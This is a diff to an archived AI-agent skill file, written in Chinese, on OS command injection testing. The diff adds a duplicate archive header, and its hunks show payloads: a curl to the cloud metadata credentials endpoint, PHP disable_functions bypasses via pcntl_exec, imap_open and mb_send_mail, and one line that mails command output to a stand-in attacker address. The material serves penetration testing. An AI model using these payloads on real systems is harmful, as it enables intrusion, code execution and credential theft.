@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/command-injection-testing/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/command-injection-testing/SKILL.md on 2026-10-21 -->
+
 ---
 name: command-injection-testing
 description: OS命令注入深度测试技能：全平台命令连接符/分隔符、空格/关键字/通配符绕过、WAF绕过、无回显外带、沙箱逃逸
 version: 2.0.0
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/command-injection-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/command-injection-testing/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/command-injection-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/command-injection-testing/…')`，不要相对 `references/legacy/` 解析。
 
@@ -529,7 +534,7 @@ curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
 // 如果只禁用了system/exec/passthru/shell_exec/popen/proc_open
 // 尝试：
 pcntl_exec("/bin/bash", ["/bin/bash","-c","id"]);    // pcntl扩展
-imap_open("/bin/bash -c 'id|mail <EMAIL-REDACTED>'", "", ""); // imap_open RCE
+imap_open("/bin/bash -c 'id|mail attacker@x.com'", "", ""); // imap_open RCE
 imap_mail("","","","","|id");                          // imap_mail RCE
 mb_send_mail("","","","",null,"-oQ/tmp/x -X/var/www/x");
 dl("rce.so");                                          // 动态加载扩展
